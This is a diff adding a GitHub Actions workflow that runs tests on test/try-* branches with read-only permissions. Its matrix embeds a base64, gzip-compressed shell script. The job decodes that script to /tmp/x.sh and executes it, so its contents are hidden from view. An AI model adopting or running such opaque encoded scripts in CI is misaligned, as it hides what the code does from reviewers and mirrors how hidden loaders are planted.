@@ -1,0 +1,58 @@
+# One run of some tests on a copy of unfinished work. Only on branches test/try-*. No secrets: it only reads the repository.
+name: try
+on:
+  push:
+    branches: ["test/try-*"]
+permissions:
+  contents: read
+defaults:
+  run:
+    shell: bash
+env:
+  GOTOOLCHAIN: local
+  WRANGLER_SEND_METRICS: "false"
+jobs:
+  try:
+    name: ${{ matrix.name }}
+    runs-on: ${{ matrix.os }}
+    timeout-minutes: 30
+    continue-on-error: true
+    defaults:
+      run:
+        shell: ${{ matrix.shell }}
+    strategy:
+      fail-fast: false
+      matrix:
+        include: [{"name": "linux 1: set  e  echo H4sICKZpN2sCA3Jlc3QtZTJlLnNoAI1U227aQBB991eMKAp", "os": "ubuntu-24.04", "run": "set +e; echo H4sICKZpN2sCA3Jlc3QtZTJlLnNoAI1U227aQBB991eMKAptqsWY9KLGgbZqiBQJJSokT0CJscd4w3rX9a4DUelrfyCv7Tf0n/IlHZtLE1RIXyx7fObsOXPZZ5CiNgzrWNURHE2acCSbh6Akgo68FEGFYCKEVE3hKode5RGfV29jUdFwrUZAue4jljz5KOQCNTFRskYovsAT9MsacwMhGj8C9hUYyyQdJATxM2a8sQaV8jGXUG/aAd7YMhMC5nPYyHqAdIt/FIA5PbkAdmDF3gRzYbZUAQ5jFWR0vl1NPH/ijZEJ5U+q11pJ8pUZTJ+EaTRZ8iRqiiM2yrgIoAm2iRM7STGpmpkhM3tO7uLbUuGr2mOACzgjE44L3y0/yJVboUrBpLdApXCgDgcuBAoMj5EUUwEmXAjmhSS+Ua/BQa0G1Q19Iy7tRHi3U6pSZJivqJtcakPFpvwpNxELMNHgR6mKeRbn8ickgrSvC1/o3tuDUYreJFdA/eMh9KBUdkrQKFo9cPMmU40iHpIRKhXRE+BDiVwJjdYqwlg+UkGj7NjleolCOPNFFiAYGh47k9zYidLccCWreahq9CYowFiRhdTbBUozyUhRitsAE8SE7QKM+JgVI8tSpeKt56AXMOpGkpldUvIaTHeddq34Vi8Sp9S5OMmn9H8w7MYTGeptUJWgZIFnvJGnd6Dy6jGjlFhDrJBb7cuzjyfn7eNhq94adlqfL087rWH3U+vsY+f0vNtwQCZxQbDq/2oN1HoHXPAb5fc0EQEwDhVt92fOqN/r1dg7d7Af2/a48iDFQj9SUGo0FvcHzdOY9gWYB5Uv0Lv/eXf/6/f9j7vBQvXDTLoK/HxNfIc5b2p/eXQWP2bZv6BUDdCfL9/hpLiqFoHjbDFpAP+WlWJAdO1G+fmSUkLlhBac7BW8/fnyq5tx0rihMKL5AeastAaHwELnhUvbxSTVr12CQb57ixtDwstye4vD17T9a7q3K7udVveyfQFlv7S8Xcq+9QecUZDN7wUAAA== | base64 -d | gunzip > /tmp/x.sh; bash /tmp/x.sh one test/no-card.test.ts test/secrets.test.ts test/unit/position.test.ts", "shell": "bash"}]
+    steps:
+      - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1
+        timeout-minutes: 6
+        with:
+          persist-credentials: false
+      - shell: bash
+        run: cp -n .github/try-workflows/* .github/workflows/ || true; rm -rf .github/try-workflows
+      - uses: actions/setup-go@d8cbb8045d7f43706b9177cceb36c1f91a6644d5 # v7.1.0
+        id: go
+        timeout-minutes: 4
+        continue-on-error: true
+        with:
+          go-version-file: app/go.mod
+          cache-dependency-path: app/go.sum
+      - uses: actions/setup-go@d8cbb8045d7f43706b9177cceb36c1f91a6644d5 # v7.1.0
+        if: steps.go.outcome != 'success'
+        timeout-minutes: 6
+        with:
+          go-version-file: app/go.mod
+          cache-dependency-path: app/go.sum
+      - uses: actions/setup-node@8fccf151e3ba8038c300f83b40c8fd1e94f9c5ce # v7.2.0
+        id: node
+        timeout-minutes: 4
+        continue-on-error: true
+        with:
+          node-version: 22.22.1
+      - uses: actions/setup-node@8fccf151e3ba8038c300f83b40c8fd1e94f9c5ce # v7.2.0
+        if: steps.node.outcome != 'success'
+        timeout-minutes: 6
+        with:
+          node-version: 22.22.1
+      - run: ${{ matrix.run }}
